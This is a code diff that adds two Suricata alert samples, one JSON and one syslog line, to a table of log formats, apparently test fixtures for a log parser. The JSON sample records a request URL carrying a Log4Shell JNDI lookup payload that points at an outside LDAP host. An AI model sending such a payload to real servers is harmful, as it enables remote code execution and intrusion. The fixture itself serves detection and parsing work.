@@ -76,6 +76,14 @@ const DEVICES: &[(&str, &str)] = &[
         "JSON of Docker with JSON in it",
         r#"{"log":"{\"level\":30,\"time\":1798801199000,\"pid\":12,\"hostname\":\"api-1\",\"msg\":\"user logged in\",\"user\":\"ann\",\"ip\":\"203.0.113.7\"}\n","stream":"stdout","time":"2027-01-01T10:59:59.123456789Z"}"#,
     ),
+    (
+        "Suricata",
+        r#"{"timestamp":"2027-01-01T10:59:59.069999+0000","flow_id":2013270258343824,"pcap_cnt":7,"event_type":"alert","src_ip":"203.0.113.7","src_port":51234,"dest_ip":"192.0.2.1","dest_port":80,"proto":"TCP","pkt_src":"wire/pcap","tx_id":0,"alert":{"action":"allowed","gid":1,"signature_id":2034567,"rev":2,"signature":"ET EXPLOIT [Example] Log4j jndi, in the URI","category":"Attempted Administrator Privilege Gain","severity":1,"metadata":{"affected_product":["Any"],"attack_target":["Server"],"cve":["CVE_2021_44228"],"mitre_tactic_id":["TA0001"],"mitre_technique_id":["T1190"],"signature_severity":["Critical"]}},"http":{"hostname":"shop.example","url":"/?x=${jndi:ldap://203.0.113.9/a}","http_user_agent":"curl/8","http_content_type":"text/html","http_method":"GET","protocol":"HTTP/1.1","status":200,"length":2},"app_proto":"http","direction":"to_server","flow":{"pkts_toserver":4,"pkts_toclient":3,"bytes_toserver":305,"bytes_toclient":242,"start":"2027-01-01T10:59:59.009999+0000","src_ip":"203.0.113.7","dest_ip":"192.0.2.1","src_port":51234,"dest_port":80}}"#,
+    ),
+    (
+        "Suricata in one line",
+        "<33>Jan  1 15:25:15 fw suricata[91]: [Drop] [1:2034567:2] ET EXPLOIT [Example] Log4j jndi, in the URI [Classification: Attempted Administrator Privilege Gain] [Priority: 1] {TCP} 203.0.113.7:51234 -> 192.0.2.1:80",
+    ),
 ];
 
 /// `n` rules shaped like Sigma's public ones for commands and web requests.
